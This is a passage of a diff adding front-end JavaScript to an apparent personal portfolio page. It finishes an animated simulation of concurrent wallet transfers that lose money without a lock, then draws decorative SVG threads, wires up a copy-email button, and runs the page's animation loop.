+        const f = clamp(s * 1.5); const k = f * f, w = (cx - t.x1) * .55 + t.lean * 60; x.moveTo(t.x1, H); x.quadraticCurveTo(mix((cx + t.x1) / 2, t.x1 + w * .4, k), mix((cy + H) / 2, H - 20 - Math.abs(t.lean) * 24, k), mix(cx, clamp(t.x1 + w, 4, W - 4), k), mix(cy, H - 3, k));
+      } x.stroke();
+    } x.setLineDash([]);
+    const b = done ? j.snaps[done - 1] : start; out.forEach((o, i) => { const s = inr(b[i]); if (o.textContent !== s) o.textContent = s; });
+    const end = done === 100, tot = add(b), diff = tot - 240000; box.classList.toggle('bad', diff !== 0);
+    $('#sumN').textContent = inr(tot, 2); $('#sumT').textContent = !end ? `after ${done} of 100 transfers.` : diff === 0 ? 'in all five wallets, before and after. The books balance.' : `should be ₹2,40,000.00. ${inr(Math.abs(diff))} ${diff < 0 ? 'vanished' : 'appeared from nowhere'}, and ${T.filter(t => !t.ok).length} of the 100 transfers got overwritten.`;
+    if (end && !j.told && j.t0 > 0) { j.told = true; $('#say').textContent = `Total ${inr(tot, 2)}, ${$('#sumT').textContent}`; }
+    j.busy = busy || !end;
+  }
+  function start_() { if (!W) size(); job = { ...simulate(safe, seed), t0: performance.now(), busy: true }; strings(job); seed += 7; }
+  const set = v => { safe = v; lock.setAttribute('aria-checked', v); $('#lockT').textContent = v ? 'on' : 'off'; };
+  lock.addEventListener('click', () => { set(!safe); start_(); }); $('#run').addEventListener('click', start_);
+  job = { ...simulate(true, 7), t0: -1e6, busy: false };
+  new IntersectionObserver((e, o) => { if (e[0].isIntersecting && !seen) { seen = true; o.disconnect(); start_(); } }, { threshold: .45 }).observe(c);
+  return { size, tick(now) { if (job.busy) paint(now); }, redraw() { paint(performance.now()); } };
+})();
+
+/* ======================================================================
+   The thread through the rest of the page
+   ====================================================================== */
+const threads = (() => {
+  const all = $$('[data-thread]').map(svg => ({ svg, sec: svg.parentNode, kind: svg.dataset.thread, c: cord(svg, 4), knots: [] }));
+  const root = document.documentElement;
+  function size() {
+    const g = parseFloat(getComputedStyle($('.story')).paddingLeft), X = g + 9; root.style.setProperty('--threadX', X);
+    for (const t of all) {
+      const W = t.sec.clientWidth, H = t.sec.clientHeight, top = t.sec.getBoundingClientRect().top; t.W = W; t.H = H; t.top = top + scrollY; t.svg.setAttribute('viewBox', `0 0 ${W} ${H}`);
+      t.knots.forEach(k => k.g.remove()); t.knots = []; let p;
+      const marks = s => $$(s).map(n => n.getBoundingClientRect().top - top + 15);
+      if (t.kind === 'awake') {
+        const tall = innerWidth <= innerHeight, w = tall ? [.589, .789] : [.6035, .8185], x = tall ? .372 : .481, r = W * .012;
+        p = [[W * x, -6], [W * (x - .002), H * .3], [W * (x + .004), H * .56], [W * w[0] - r * 2.2, H * w[1] - r * 1.5], [W * w[0] + r, H * w[1] - r * .4], [W * w[0], H * w[1] + r], [W * w[0] - r, H * w[1]], [W * w[0] + r * .4, H * w[1] - r], ...(tall ? [[W * .8, H * .9], [W - 13, H + 6]] : [[W * .625, H * .91], [W * .62, H + 6]])];
+      }
+      if (t.kind === 'story') { const m = marks('#steps li time').map(v => v - 8); const e = W < 900 ? m[m.length - 1] + 64 : H - 190; p = `M${X} -6L${X} ${e}C${X} ${e + 50} ${X * .7} ${e + 62} -30 ${e + 64}`; t.at = m; }
+      if (t.kind === 'sofar') { const m = marks('#life>li>h3').map(v => v + 3); p = `M-30 ${m[0] - 62}C${X * .5} ${m[0] - 62} ${X} ${m[0] - 56} ${X} ${m[0]}L${X} ${H - 190}C${X} ${H - 40} ${W * .5} ${H - 170} ${W * .5} ${H + 6}`; t.at = m; }
+      if (t.kind === 'contact') { const h = $('#hole').getBoundingClientRect(), y = h.top - top + h.height / 2; p = [[W * .5, -6], [W * .5 + 1, y * .5], [W * .5, y]]; }
+      t.c.set(typeof p === 'string' ? p : spline(p, .8));
+      (t.at || []).forEach(y => {                // a knot at every entry
+        const k = el('g', { transform: `translate(${X} ${y})`, fill: 'none', 'stroke-width': 4.4 }, t.svg), d = 'M-9 -5C4 -13 13 -1 4 5S-14 7 -8 -1 9 -9 9 4';
+        const o = el('path', { d, stroke: '#d42a41' }, k); el('path', { d: twist(o, o.getTotalLength(), 4.4).d, stroke: '#ffe08c', 'stroke-width': 2 }, k); t.knots.push({ g: k, y });
+      });
+      t.key = null;
+    }
+  }
+  return { size, tick(y) {
+    const h = innerHeight; for (const t of all) {
+      if (y + h < t.top || y > t.top + t.H + 60) continue; const tip = calm ? 1e9 : y + h * (t.kind === 'contact' ? .9 : .64) - t.top, l = Math.round(calm ? t.c.len : t.c.toY(tip)); if (l === t.key) continue; t.key = l;
+      t.c.draw(l); t.knots.forEach(k => { k.g.style.display = tip >= k.y ? '' : 'none'; });
+    }
+  } };
+})();
+
+/* ======================================================================
+   Contact
+   ====================================================================== */
+{
+  const b = $('#copy'), mail = 'chaitanyashimpi1010@gmail.com'; let t = 0;
+  b.addEventListener('click', async () => {
+    let ok = false; try { await navigator.clipboard.writeText(mail); ok = true; } catch (_) { const r = document.createRange(); r.selectNodeContents($('.mail')); const s = getSelection(); s.removeAllRanges(); s.addRange(r); try { ok = document.execCommand('copy'); } catch (_) {} }
+    b.textContent = ok ? 'Copied' : 'Email selected, press copy'; clearTimeout(t); t = setTimeout(() => { b.textContent = 'Copy email'; }, 2400);
+    if (ok && !calm) $('#flash').animate([{ opacity: 0 }, { opacity: 1, offset: .12 }, { opacity: 0 }], { duration: 620, easing: 'ease-out' });
+  });
+}
+
+/* ======================================================================
+   One loop for everything
+   ====================================================================== */
+let lastW = 0, lastH = 0, wait = 0;
+function sizeAll() { lastW = innerWidth; lastH = innerHeight; threads.size(); gate.size(); siem.size(); loom.size(); threads.size(); if (!loom.done) { loom.done = 1; loom.redraw(); } }
+addEventListener('resize', () => { if (innerWidth === lastW && Math.abs(innerHeight - lastH) < 90) return; clearTimeout(wait); wait = setTimeout(sizeAll, 120); });
+document.fonts.ready.then(sizeAll); addEventListener('load', sizeAll); new ResizeObserver(() => { clearTimeout(wait); wait = setTimeout(() => threads.size(), 120); }).observe(document.body);
+sizeAll();
+let then = performance.now();
+requestAnimationFrame(function frame(now) { const dt = Math.min(.05, Math.max(.001, (now - then) / 1000)), y = scrollY; then = now; gate.tick(y, dt); tower.tick(y, dt); siem.tick(y); loom.tick(now); threads.tick(y); requestAnimationFrame(frame); });
+}
+</script>
+</body>
+</html>
